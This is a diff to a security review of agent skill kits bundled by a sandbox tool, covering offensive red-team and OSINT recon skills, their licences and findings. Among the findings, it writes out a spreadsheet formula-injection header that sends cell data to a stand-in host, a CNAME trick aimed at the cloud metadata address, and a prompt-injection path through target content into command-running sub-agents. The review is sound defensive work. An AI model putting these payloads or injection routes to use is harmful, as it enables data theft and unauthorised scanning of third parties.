+- **`cobalt-strike-aggressor-development`** and its stub **`cobalt-strike-aggressor-reference`** (review of 0.2.83) - the
+  content of the skill is Cobalt Strike's Aggressor function documentation (`references/aggressor-functions/`, 423 files, and
+  `bof.md`/`cobaltstrike.md`) converted from Fortra's documentation: copyright Fortra, not openly licensed (one file,
+  `vpn_tap_delete.md`, still ends with "Copyright (c) Fortra, LLC ... All trademarks"). The upstream repository's
+  Apache-2.0 cannot grant Fortra's rights, and sandbox-ai has no licence to redistribute it - the same reason
+  `claude-d3js-skill` was never vendored. The Sleep manual copied beside it (`references/sleep-functions`, `sleep.md`) goes
+  with the skill (its text is the skill's own). `cobalt-strike-aggressor-reference` only says "use
+  `$cobalt-strike-aggressor-development`". Dependents checked: no other kept skill needs either (`cobalt-strike-beacon-interpreter`
+  says to consult the Aggressor development skill "if it is available and needed; this skill remains usable on its own";
+  `c2-bof-development` only names `&bof_pack`).
+- **`cobalt-strike-malleable-c2-development`** (decision of the human, 2026-12-16) - its 22 references
+  (`references/malleable-c2/`, 15 files, and `references/malleable-postex/`, 7) read like Cobalt Strike's user guide (the
+  Fortra manual): no source stated in the files, no licence that allows redistribution, the same reason as the Aggressor
+  documentation. Its SKILL.md is an overview of one paragraph and two links (`./references/malleable-c2/index.md`,
+  `./references/malleable-postex/index.md`): without the references it has no content, so the skill goes whole. The
+  reference test now also reads the markdown links of every SKILL.md and refuses one to a file of its own folder that the
+  kit lacks, so a skill left without its references cannot ship by accident.
+
+**Left out (every kept skill, categories):** plugin manifests (`.claude-plugin/`, `.codex-plugin/`), MCP server
+manifests (`plugins/bloodhound/mcp/`, `plugins/report-drafting/mcp/` - sandbox-ai's MCP catalog is the way), CI and
+a git hook (`.github/`, `.githooks/`), the upstream repository's own maintenance CLI (`tools/`), a devcontainer,
+repository-root Codex CLI agent profiles (`agents/*.toml`: model/sandbox_mode/developer_instructions, a format none
+of the kit's agents read), and plugin-level README/ownership/icon files. (The one-time scripts that scraped and converted
+the Sleep/Aggressor function reference docs went out with `cobalt-strike-aggressor-development`.) `kit.json`'s `left_out`, `left_out_reasons`, `left_out_skills` and `left_out_files`
+give the full, file-level account.
+
+**Binaries, never vendored:** `com-proxy-triage`'s `assets/koppeling-netclone/` holds 11 prebuilt `.exe`/`.dll`
+files (Koppeling's NetClone proxy generator and its NuGet dependencies, per the upstream repository's own
+`tools/maintenance/provenance.toml`). Left out unreviewed; the skill is incomplete without them. It expects them at
+that path - build `NetClone.csproj` from [monoxgas/Koppeling](https://github.com/monoxgas/Koppeling) with the NuGet
+packages `provenance.toml` names (CommandLineParser, PeNet, PeNet.Asn1, System.Security.Cryptography.Pkcs,
+Validation, the xunit/Xunit.SkippableFact test libraries NetClone links against), or supply your own COM-hijack
+proxy tooling at the same path.
+
+**Large data, vendored:** `cwe-code-review/references/cwe-records.jsonl` (~5.5 MiB) and `cwe-catalog-metadata.json`
+(~1.0 MiB, about 6.6 MiB together) are MITRE's CWE 4.20 catalogue (2026-04-30) and its XSD-derived metadata,
+copyright The MITRE Corporation, under the [CWE Terms of Use](https://cwe.mitre.org/about/termsofuse.html) (free to
+use for research, development and commercial purposes, with attribution - given in the kit's `NOTICE`). Vendored
+because the skill's `scripts/cwe_lookup.py` reads them directly by relative path and the skill is a stub without
+them; no network call, pure `json`/`argparse` standard-library code.
+
+**Findings (every vendored file scanned; every `SKILL.md`, the two licence files, `cwe_lookup.py` and
+`build_cwe_references.py` read in full):**
+
+- **note: offensive/red-team content by design**, like `bughunter` and `ffuf`. (The phishing/vishing pretext and
+  credential-harvest landing-page skills are among those left out, above.) `secret-scan` scans GitHub orgs/repos/users for exposed secrets; `com-proxy-triage`,
+  `linux-process-injection`, `macos-initial-access`, the `cobalt-strike-*`, `mythic-*` and `oc2-*` skills, and
+  `sccm-takeover-relay` teach Windows/macOS/Linux execution, persistence and C2 tradecraft. None of this is hidden:
+  every skill says so in its own description, and scope stays the human's and the allow-list's, as with `bughunter`.
+- **ok: no prompt-injection, concealment or exfiltration phrasing.** The scan (every vendored file, for the phrases
+  `docs/skills-review.md`'s Method lists, plus a second pass for "silently"/"conceal"/"without telling") found one
+  hit - `cobalt-strike-malleable-c2-development/references/malleable-postex/pe_and_memory_indicators.md`'s "the
+  `eaf_bypass` option is silently disabled" (that skill is now left out) - which documents Cobalt Strike's own EAF-bypass
+  behaviour, not an instruction to the agent. No invisible or bidirectional Unicode; one base64 blob
+  (`plugins/bloodhound/references/examples/jamfhound/objects/script.json`, not vendored: it is the plaintext script
+  two lines above it, re-encoded, as Jamf's own API shape - moot once the `bloodhound` plugin is left out).
+- **ok: no network calls, process spawning or credential handling beyond what each skill's own description names.**
+  The scan of every script found: `cwe_lookup.py`/`build_cwe_references.py` (standard library, local files only);
+  `boflint.py` (a COFF/BOF linter, no I/O beyond the file given); `generate_codex_activity_report.py` (reads local
+  Codex session logs, sqlite and zip, no network); `image-to-icns.py` (`subprocess` to macOS's own `iconutil`/`sips`
+  for `.icns` packaging). `com-proxy-triage`'s `Initialize-ComHijackHost.ps1` downloads the official Microsoft Visual
+  Studio Build Tools (`https://aka.ms/vs/17/release/vs_BuildTools.exe`) as a build dependency - needs the host
+  allowed, like any build step. `secret-scan`'s and `proxychains-tunnel`'s own scopes (scanning repos, checking
+  egress IP via `icanhazip.com`) are the skill's stated purpose, not incidental.
+- **note: MCP tool documentation, no server bundled.** `oc2-ops`, `ghostwriter-mcp`,
+  `ghidra-mcp-analysis` and `binary-ninja-mcp-analysis` document calling an MCP server's tools (`bloodhound_mcp`,
+  `oc2`, Ghostwriter, Ghidra/Binary Ninja bridges) that sandbox-ai's MCP catalog does not (yet) package under those
+  names; the skills degrade to a written plan when the server is absent, as `bughunter`'s MCP-naming skills do.
+- **ok: `./sandbox-ai privacy-check` on the staged kit** finds only warn-level `password-in-url` matches in
+  `ludus-development/references/configuration.md` (shoutrrr notification-URL syntax placeholders, e.g.
+  `"[password-in-url]/topic"`) - no secret, no block, no `sandbox/privacy.py` allow rule needed (unlike bughunter's
+  scanner-rule false positives).
+- **note: licences (review of 0.2.83).** The upstream repository states Apache-2.0 for everything; part of the content has
+  other terms, which `NOTICE` now names instead of "covers every vendored file except": the 13 OWASP-based summaries of
+  `owasp-security-code-review/references/` (each opens "Local summary based on the OWASP ... Cheat Sheet"; the OWASP Cheat
+  Sheet Series is **CC BY-SA 4.0**, so share-alike applies to them); `openssf-python-review`'s rule index (condensed from the
+  OpenSSF Secure Coding One Stop Shop for Python, **CC BY 4.0**); `cpp-core-guidelines`' condensed reference (the ISO C++ Core
+  Guidelines, Standard C++ Foundation, a permissive MIT-style licence); the MITRE CWE data and the Beacon interpreter's
+  second Apache-2.0 licence, as before; and Fortra's Aggressor documentation, which is not shipped. These are the original
+  works' terms as their projects state them; which sentences are verbatim was not checked file by file. `THIRD-PARTY.md`
+  says the same.
+- **ok: name collisions.** None of the 60 kept skill names collide with sandbox-ai's own skill or any other
+  built-in kit's skills (checked against `hallmark`, `superpowers`, `playwright-skill`, `hyperframes`,
+  `security-audit`, `design-system`, `ffuf`, `tdd`, `bughunter`, `egm`, `supply-chain`).
+## osint
+
+**Upstream:** elementalsouls/Claude-OSINT (Sachin Sharma, the author of Claude-BugHunter; no version number, a `CHANGELOG.md`).
+**Licences:** code MIT (`LICENSE`, `Copyright (c) 2026 Sachin Sharma`), documentation and skill content CC BY 4.0
+(`LICENSE-CONTENT`); the upstream README says: "Code (Python helpers, shell scripts) - MIT; Content (skill methodology,
+wordlists, regex catalogs, severity rubrics, docs) - CC BY 4.0". Both files are vendored; sandbox-ai's `NOTICE` says which
+covers what (the scripts: MIT; SKILL.md, README.md, the wordlist: CC BY 4.0) and gives the CC BY 4.0 attribution.
+Reviewed 2026-12-16.
+
+**Pin:** `c359ec1b44d01d324ba98698277e96ccbcd3e890`, 2026-10-21T03:50:34+05:30, the newest commit of `main` (a doc line
+added to a list of Telegram tools; 56 days old): nothing newer exists. Upstream's tree has 87 files and ten `SKILL.md` (nine
+under `skills/`, a tenth in `.claude/skills/run-claude-osint`, the repository's own smoke-test skill).
+
+**What is vendored:** 16 upstream files, 365,696 bytes: the skill `osint-autopilot` (`SKILL.md`, `README.md` and six files in
+`scripts/`: `recon_pipeline.sh`, `host_enum.workflow.js`, `findings_gen.py`, `build_xlsx.py`, `wordlist.txt`,
+`requirements.txt`) the six runbooks `cloud-saas-exposure`, `continuous-exposure-monitoring`, `email-domain-security`,
+`exposure-risk-quantification`, `identity-provider-recon` and `org-attack-surface` (their `SKILL.md` only; added 2026-12-16
+after the first edition of this review, reviewed below) and the two licence files, byte for byte (`kit.json` lists SHA-256, git
+blob id and mode of each).
+
+**Left out** (`kit.json`: `left_out`, `left_out_reasons`):
+
+- **The six READMEs of the six runbooks** (`skills/NAME/README.md`): repository documentation for readers of the GitHub page
+  (name, version, section count, links to the companions); the skill is the `SKILL.md`, which is complete without it.
+- **Descriptions over 1024 characters (decision of the human, 2026-12-16): shipped, shortened at install.** Six of the nine
+  skills have a front-matter description of 1065 to 2538 characters (`cloud-saas-exposure` 1719, `continuous-exposure-monitoring`
+  1895, `email-domain-security` 1594, `exposure-risk-quantification` 1065, `identity-provider-recon` 2006,
+  `org-attack-surface` 2538; `offensive-osint` has 2778). Codex and OpenCode take at most 1024. The kit's files stay byte for
+  byte upstream's; `kits.stage` (and `kits attach`) rewrite the `description` line of the **staged copy** for every agent but
+  Claude Code: cut after the last sentence end that fits, else at the last word, then an ellipsis, written as one quoted YAML
+  line; body and other files unchanged; the dry run and the start say which skills were shortened. Claude Code gets the full
+  text. Which agents have the limit: Codex and OpenCode enforce it (`tests/test_vendored_skills.py` has held every shipped skill
+  to it since 0.1.94; the Agent Skills format both follow caps `description` at 1024, as the superpowers kit's
+  `writing-skills/references/anthropic-best-practices.md` quotes). OpenCode 2 is OpenCode's successor with the same skill
+  loader; for the other eleven agents nothing in the repository says either way, so they are treated as limited (cutting a
+  description that was not too long for them costs a little of its trigger text, nothing else). `kits.NO_DESCRIPTION_LIMIT`
+  lists the exception.
+- **`osint-methodology`, because the kit bughunter ships a skill of that name** (and `offensive-osint`, which is left out
+  anyway). Compared: bughunter's `offensive-osint` is v3.0.0 (SKILL.md 34 KB with 15 references, 322 KB in all, a 48-pattern
+  secret catalog; it took Claude-OSINT's v2.1 in bughunter's #43 of 2026-07-01), Claude-OSINT's is v2.2 (one file of 232 KB,
+  an 80-pattern catalog, an APK pipeline); `osint-methodology` is "version 2.3" in both, but bughunter's is 94 KB with 33
+  sections and other wording, Claude-OSINT's 35 KB with 18, and 255 of its 354 non-empty lines are not in bughunter's file.
+  Neither is the other's older text, so neither is a copy to drop. **How both coexist:** `kits.scan` refuses a skill name
+  that two named kits bring ("skill 'X' comes from both ... remove or rename one"), and a start that names
+  `--kit osint --kit bughunter` is likely: so osint carries neither name, and `osint-autopilot` finds its companion
+  `osint-methodology` in bughunter when both are named (`tests/test_vendored_skills.py` plans that start for all 15 agents,
+  and a generic test refuses any two built-in kits that share a skill name). Alone, osint-autopilot works without it: its text
+  carries the stages. (Open for the human: shipping Claude-OSINT's `osint-methodology` instead would make osint and
+  bughunter exclusive.)
+- `test_domain_guard.sh` (a self-test of the scripts' domain check), `.claude/` (the repository's own project skill and
+  smoke script), `.githooks/`, `.github/`, `tests/`, `assets/`, `scripts/` (CI counters), `docs/`, `examples/` and the
+  top-level documentation: development aids and pictures, not used by the skill.
+
+**Method:** the scan of the method above over every file under `skills/` (all nine skills, the left-out ones included, to know
+what is not shipped; every hit read in context), and a full read of everything vendored: `SKILL.md`, `README.md`, the three
+scripts, the workflow, the wordlist and `requirements.txt`. (The six runbooks added later have their own read-through, below.) Of the left-out skills the authorisation sections of
+`osint-methodology` (§0-§6, the pipeline table), the "no spray" lines of `identity-provider-recon`, the embedded Python of
+`email-domain-security` and the cron and webhook blocks of `continuous-exposure-monitoring` were read, and the two scripts of
+`offensive-osint` (`secret_scan.py`: offline; `h1_reference.py`: byte-identical to bughunter's, reviewed there). The PyPI
+names the skills install were looked up on 2026-12-16.
+
+**Findings:**
+
+- **ok: no concealed instructions.** No invisible or bidirectional characters, no HTML comment, no long base64 blob, no
+  `curl | sh`, no persistence or reverse-shell string except documented attack examples (`authorized_keys` through an open
+  Redis, a cron example for a re-scan). "Silently" occurs in advice to the operator (do not silently drop results);
+  "system prompt" in the READMEs' "attach to a Claude.ai project" lines. No telemetry, analytics or update check; the
+  webhook text of `continuous-exposure-monitoring` (left out) is for the operator's own Slack.
+- **note: osint-autopilot probes actively and asks little.** Its "hard gates" are the scope question if authorisation has not
+  been asserted, Stage 6 (credential replay, injection: never run) and a sibling domain outside the scope. Everything else
+  runs without asking: `dig`, `whois` and `curl` against every subdomain found (and `/version` of the `auth.` and `iam.`
+  hosts), an `nmap -Pn` of 15 ports of the addresses the subdomains resolve to (10 minutes at most; see the risk below), `gau` and `waybackurls`, a sweep of the
+  first-party JavaScript of up to 60 hosts for keys and endpoints, and sub-agents (the workflow's `parallel(agent(...))`,
+  `agentType: 'general-purpose'`) that run `ffuf` at 25 requests a second against every responsive host. The prompt the
+  workflow gives its sub-agents begins "Authorized red-team recon (signed SOW)" and the workbook's Summary sheet says
+  "Authorization: Signed SOW": the claim is written in, not checked. The osint-methodology it follows (not vendored) is more
+  careful than bughunter's `redteam-mindset` (a soft scope check, no scanning "outside explicit `--aggressive` mode",
+  "stop and consult the engagement lead" on a WAF block); autopilot's "do NOT deliver a thin passive first pass" goes the
+  other way. **Verdict: kept; the README says it first.** In a sandbox the allow-list (`--allow-host`) is the hard scope and
+  the approvals stay with the human.
+- **note: the target's name goes to third parties.** `recon_pipeline.sh` requests `rdap.org`, `crt.sh`,
+  `api.certspotter.com`, `login.microsoftonline.com` (realm and OIDC metadata of the domain) and `cavalier.hudsonrock.com`
+  (breach lookup of the domain, no key) and, when the realm names an Okta org, that host; `whois`, `subfinder` and `gau` use
+  their own sources. Each host must be allowed at the start, and the domain is then known to it.
+- **note: what it writes, and where.** `~/Research/engagements/DOMAIN/` (the start's kept HOME): evidence per stage, a
+  SHA-256 sidecar per file, `run-log.jsonl`, `findings/findings.csv`, the workbook. The JavaScript sweep writes the strings
+  that look like keys (AWS, Google, Slack, GitHub, JWTs, private-key headers) found in the target's scripts to
+  `evidence/js/js-secrets.txt` in plain text, and the workbook's "Secrets & Keys" sheet lists them: they are the target's
+  secrets, now in your files. Nothing is sent anywhere by the skill. Its text names `~/.claude/skills/osint-autopilot` (for
+  other agents the skills sit elsewhere) and a "feedback memory `osint-full-pipeline-default`" of the author's own;
+  `shasum` and the Apple-silicon notes are macOS habits (`shasum` is Perl's on Debian).
+- **ok: the scripts (read in full).** All three entry points check the domain with one regular expression (a dotted
+  hostname: no `..`, no leading `-`) before any path or command is built, and the shell quotes it. The `xargs ... sh -c` lines
+  receive host names filtered by `^[a-z0-9._-]+\.DOMAIN$`. `findings_gen.py` runs `curl` through `subprocess` with a list, no
+  shell, once per site for its WordPress check, and is otherwise rules over files (no `eval`, no `exec`); `build_xlsx.py`
+  opens no socket. `host_enum.workflow.js` only builds the sub-agents' prompts and parses `args`. **Correction (review of
+  0.2.83):** "read in full, ok" was too much; two behaviours of these scripts were missed, below, and the earlier sentence
+  that `build_xlsx.py` writes only hostnames, paths and fixed texts was wrong for two columns (below).
+- **risk (not fixed; said in the README): the nmap target list is chosen by the target's DNS** (`recon_pipeline.sh`). The
+  resolve step is `dig +short NAME A | grep -E "^[0-9]" | paste -sd,`: `dig +short A` also prints the target of a CNAME, and
+  one that starts with a digit passes the filter. The port step then takes `grep -oE '([0-9]{1,3}\.){3}[0-9]{1,3}'` from
+  `resolved.txt` into `public-ips.txt`, dropping only 10/8, 172.16/12 and 192.168/16, and runs `nmap -Pn ... -iL`. A subdomain
+  answering `x.example.com CNAME 169.254.169.254.nip.io.` (or `127.0.0.1.nip.io.`) makes the pipeline scan the cloud metadata
+  address or loopback; the text processing was reproduced, nmap itself was not run. A false "internal IP leak" is the
+  smaller effect. Even without a hostile answer the "public IPs" are whatever the subdomains resolve to (CDN, SaaS and cloud
+  addresses of other owners), not the domain's own, so the earlier "nmap of the public IPs" was too narrow a description.
+  The files stay unchanged. **What the sandbox does about it:** the start's firewall is default deny
+  (`sandbox/agent_sandbox.py`, `firewall_rules()`: `chain output ... policy drop`), so nmap packets to an address the start
+  has not opened are dropped and logged (the denied sets); no rule opens 169.254.0.0/16, and a name that resolves only to
+  non-public addresses is refused when it is allowed (`approvals.public_addresses`, `sandbox/approvals.py`, used by
+  `net.public_resolver`: no loopback, private, link-local or NAT64 address), so the metadata address is not reached unless
+  the human opened it (`--allow-tcp`, `--allow-net`, or `--egress-all-allow`, which reaches the local network:
+  `docs/guide/network.md`). It does **not** refuse those addresses by a rule of its own for the agent: the metadata and
+  link-local refusal lists (`vpn_runtime.EGRESS_METADATA`, `EGRESS_REFUSED`) belong to the MCP servers' egress. And the
+  sandbox's own loopback is open (`oifname "lo" accept` in the same chain), so a `127.x` target is a scan of the sandbox
+  itself: it reaches nothing of the host or of a third party, and shows services of the sandbox (its DNS stub, the proxy's
+  port) as an "internal leak" of the target. The allow-list is the scope; the README says so.
+- **risk (not fixed; said in the README): spreadsheet formula injection from the target's headers.** `probe()` writes
+  `host|code|Server|Location` of every HTTPS response to `http-probe.txt`; `build_xlsx.py` puts `Server` and `Location` into
+  the "Live Hosts" sheet (columns C and E, `ws.append`). openpyxl stores a `str` that starts with `=` as a formula, so a
+  target that answers `Server: =HYPERLINK("https://x/?"&A2,"ok")` (or any formula) puts a live formula into the workbook the
+  human opens in Excel or LibreOffice. Plausible by reading the code; openpyxl is not installed here, so it was not run. The
+  Secrets sheet cannot start with `=` (its strings start with the host). Counter-measure: the README says to open the
+  workbook with formulas off or to treat those columns as untrusted; the file is not edited.
+- **note: prompt-injection path from the target's content.** The workflow's sub-agents (`agentType: 'general-purpose'`, with
+  Bash) read target-controlled pages and scripts, and their notes feed a synthesis agent: content of the target can steer
+  an agent that runs commands (plausible, not demonstrated). The sub-agents are told "Authorized red-team recon (signed SOW)"
+  and the workbook says "Authorization: Signed SOW" whatever you said. Counter-measures: the allow-list is the hard scope and
+  the approvals stay on; the README names the path.
+- **note: links to skills that are not in the kit.** `osint-autopilot/README.md` links `../osint-methodology/` and
+  `../offensive-osint/`: skills that come with the kit `bughunter` (`--kit bughunter`; the same names, so osint carries
+  neither). Without bughunter the links lead nowhere; the README of the kit says so. The skill's text also names
+  `~/.claude/skills/osint-autopilot` and a "feedback memory" of the author's own.
+- **note: installs and tools.** `go install github.com/ffuf/ffuf/v2@latest` if ffuf is missing; `pip install -r
+  requirements.txt` (`openpyxl`: PyPI, first uploaded 2010, the library's own project). In a sandbox they go through the
+  package guard and the registries the start allows. It needs subfinder, gau, waybackurls, ffuf, nmap, whois, jq and dig:
+  the images do not have them (`sandbox-ai images extend`); the workflow script needs Claude Code's `Workflow` tool, other
+  agents follow the same steps by hand.
+- **risk (not shipped): `offensive-osint` tells the agent `pip install graphql-cop`** (line 2487), the install that the
+  advisory GHSA-7r2g-4cwq-g66g was about and that bughunter's fix commit replaced: no such project is on PyPI (404 on
+  2026-12-16), so anyone can register the name. Claude-OSINT has no fix at the pin. The skill is left out for its description,
+  so the line does not ship; whoever brings `offensive-osint` back must have that line fixed first. The other `pip` names of
+  that skill are their tools' projects (PyPI, 2026-12-16): `s3scanner` (Dan Salmon, sa7mon/S3Scanner), `apkleaks`
+  (dwisiswant0), `clairvoyance` (Nikita Stupin), `sslyze` (Alban Diquet), `androguard` (desnos), `awscli` (AWS),
+  `google-play-scraper` (JoMingyu); `pyjarm` is a 2021 port by another author, not Salesforce's JARM (as noted for bughunter).
+- **The six runbooks, read in full (each `SKILL.md`, 608 to 1063 lines, 305 KB together; added 2026-12-16).** Text only: no
+  script, no helper file ships with them. Checked in all six: invisible or bidirectional characters (none), HTML comments (none),
+  base64 blobs (none), "ignore/never tell/do not ask" instructions (none), `curl | sh` (none).
+  - **ok: prompt injection.** Every one of them narrows the agent: "assets you own or have written authorisation to assess",
+    no spoofed mail or `RCPT TO` probe (`email-domain-security` 53, 127, 579), no object download, package registration or AWS
+    call with a decoded account id (`cloud-saas-exposure` 162-181), no `--validate` on a schedule
+    (`continuous-exposure-monitoring` 191-211, 288), a soft-scope question before the one active pass
+    (`identity-provider-recon` 116-119) and `discover_only` candidates that are never auto-scanned (`org-attack-surface`).
+    Unlike osint-autopilot none of them claims a signed SOW. Their changelogs say they are "transcribed from a production ASM
+    implementation" (`asm_reference_impl`, a tool named `asm-cli`; not shipped, not installed, not verifiable): commands that use
+    it (`asm-cli scan`, `monitor`, `diff`) do nothing without it.
+  - **ok: installs.** None. `email-domain-security` says "no `pip install`" (stdlib Python plus `dig`); the others are `curl`,
+    PowerShell and `jq`. So there is no package name to be squatted; the tools they name for their reference implementation
+    (`nuclei`, `Shodan`, `asm-cli` ...) are mentioned, not installed. If a later edition adds an install, its names are to be
+    looked up first.
+  - **note: network targets** (the target's name is in each request; each host needs `--allow-host`).
+    `cloud-saas-exposure`: `{name}.s3.amazonaws.com`, `storage.googleapis.com`, `{name}.blob.core.windows.net` (one `GET` per
+    guessed bucket name, up to 90 per token, `curl -sk`: no certificate check), `registry.npmjs.org`, `www.npmjs.com`,
+    `pypi.org` (does the internal package name exist: dependency confusion).
+    `continuous-exposure-monitoring`: `raw.githubusercontent.com` (ransomwatch), `api.ransomware.live`, `hn.algolia.com`,
+    `www.reddit.com` (RSS), `api.github.com/search/code` (`GITHUB_TOKEN`), `t.me/s/CHANNEL`; the watchlist terms (brand, domain,
+    e-mail pattern) go to Hacker News, Reddit and GitHub; the webhook (`hooks.slack.com`) is the operator's own.
+    `email-domain-security`: DNS `TXT` through `dig` (the system resolver; the text suggests 1.1.1.1, 8.8.8.8, 9.9.9.9 as
+    well).
+    `exposure-risk-quantification`: none (it scores what was collected; "no network calls").
+    `identity-provider-recon`: `login.microsoftonline.com` (`getuserrealm.srf`, OIDC metadata, `GetCredentialType`),
+    `autodiscover-s.outlook.com`, `autologon.microsoftazuread-sso.com`, `{org}.okta.com`, the target's `adfs.` and OIDC hosts.
+    `org-attack-surface`: `api.gleif.org`, `efts.sec.gov`, `api.opencorporates.com`, `query.wikidata.org`,
+    `reverse-whois.whoisxmlapi.com` and `api.securitytrails.com` (**both paid; keys from `$WHOISXML_KEY` and `$ST_KEY`; the
+    first is "preview, then purchase" with a quota guard**), `crt.sh`, `whois.arin.net`, `rest.db.ripe.net`, `stat.ripe.net`,
+    `api.bgpview.io`, `whois.cymru.com:43`; Shodan, Censys, ZoomEye, FOFA and BinaryEdge only as query templates.
+    No key is read from a file and none is sent to a host other than its own service's.
+  - **risk (not fixed; the text is upstream's): `identity-provider-recon` §11 sends a dummy password.** It says "never submit
+    a real password, a guessed password, or any credential", yet its Okta recipe `POST /api/v1/authn` with
+    `{"username":"alice@target","password":"x"}` (line 755) is a failed login attempt against a live account, which an Okta
+    policy may count towards a lockout; the Microsoft `GetCredentialType` oracle sends no password. Both are logged in the
+    tenant's audit trail (the skill says so) and capped at 20 candidates per tenant, behind a question to the human. Kept: the
+    skill's own gate and the allow-list are the scope; do not allow `*.okta.com` of a target you may not enumerate.
+  - **note: unattended runs (`continuous-exposure-monitoring`).** §11 (Scheduler Recipes) gives a weekly cron entry (`0 3 * * 1`, "or a file under
+    `/etc/cron.d/`", `cd /opt/asm-cli`) and a Windows `Register-ScheduledTask "AsmWeeklyDiff"` with
+    `-ExecutionPolicy Bypass -File C:\asm-cli\weekly-diff.ps1`. They are recipes for the operator's own host; an agent in a
+    sandbox follows them only if asked to, and a job in a sandbox ends with it. The skill makes a recurring
+    cadence depend on an explicit agreement and keeps `--validate` out of schedules.
+  - **note: writes outside the workspace.** `cloud-saas-exposure` writes `/tmp/body.xml` (the response of the bucket probe, in
+    the sandbox's `/tmp`). The monitoring skill's `scans/`, `reports/`, `logs/` and databases are of the absent `asm-cli`.
+    Nothing else names a path outside the project; the engagement folder under `~/Research` is osint-autopilot's.
+  - **note: a script in `email-domain-security`** (stdlib Python, lines 336-489, `dig` through `subprocess` with a list, no
+    shell): the `include:` and `redirect=` names come from the target's SPF record and become `dig` arguments without `--` or a
+    hostname check, so a value that starts with `-` would be read by dig as an option. Low risk (an agent runs the script by following
+    the text; a hostile SPF record would have to be crafted for it); the file is unchanged.
+  - **note: companions that come with bughunter.** `continuous-exposure-monitoring`, `identity-provider-recon` and
+    `org-attack-surface` link `../osint-methodology/` and `../offensive-osint/`; all six name them by section (`osint-methodology`
+    §1 "soft-scope check", `offensive-osint` §16.14 record-fetch recipes ...). Both are the skills of the kit bughunter (the same
+    names), so osint carries neither: **name `--kit bughunter` as well** and the references resolve; alone, each runbook still
+    reads on its own (the links lead nowhere; the dangling-reference test allows exactly those three files, each with its
+    reason).
+  - **ok: licence.** CC BY 4.0 (skill content): the NOTICE names the author and the licence for these six files too; they are
+    unchanged in the kit (the shortened description is only in the staged copy an agent reads, so what sandbox-ai gives an
+    agent is "adapted material" under CC BY 4.0 and the NOTICE says that it is marked as such: the ellipsis and the note).
+  - **Verdict: all six ship**; none is withheld. The privacy check blocks an AWS key id in `cloud-saas-exposure` (lines 434, 499,
+    785: `ASIA...`, the published test vector of the account-id decoding with its result `609629065308`, not a credential);
+    `sandbox/privacy.py` allows those three whole lines of that one file (`tests/test_osint_privacy.py`).
+- **ok: licences, privacy check, hooks.** Both licence files are there and the NOTICE names the author and the two licences.
+  `sandbox-ai privacy-check -a` reports nothing for the kit (its one private-key header pattern, in `recon_pipeline.sh`, is
+  not flagged), so osint-autopilot needs no `sandbox/privacy.py` allow rule (the six runbooks need one, above). No hook, no plugin manifest, no MCP configuration.
+- **Catalog:** servers of sandbox-ai's MCP catalog cover tools the skill uses (`crtsh`, `ffuf`, `nmap`, `gowitness`,
+  `whatweb`, `shodan`, `gitleaks`, `dnstwist`, `osint-mcp`, `openosint`, `maigret`): `sandbox-ai mcp add NAME`.
+
 ## supply-chain
 
 **Origin:** sandbox-ai's own kit - not third-party. Written for sandbox-ai and licensed as it is; there is no upstream
@@ -579,5 +1181,5 @@ them read-only where each agent looks; without the kit no vendored skill is ther
 plugins, and hallmark-hook's hook is unapproved until trusted; nothing is installed from the network; every sandbox
 gets the telemetry switches (always: there is no `--telemetry on`); the vendored hyperframes telemetry code sends nothing with
 them (run under Node); the recipes pin every npm package by SHA-512, run no install scripts and use Debian's browser;
-`sandbox-ai kits list --json` shows every kit with its skills per agent. The app's Kits & plugins page lists the kits
+`sandbox-ai kits list --json` shows every kit with its skills per agent. No shipped file of any built-in kit points at a relative path outside its skill folder that the kit lacks, or at a `PLUGIN_ROOT` variable, except the justified entries of an allow-list in the test (payload strings, informational links, one documented workflow route); descriptions are measured from the real front matter, folded and literal scalars included. The app's Kits & plugins page lists the kits
 and adds one to the current project (`projects/sandbox-ai-app/tests/test_kits_page.py`).
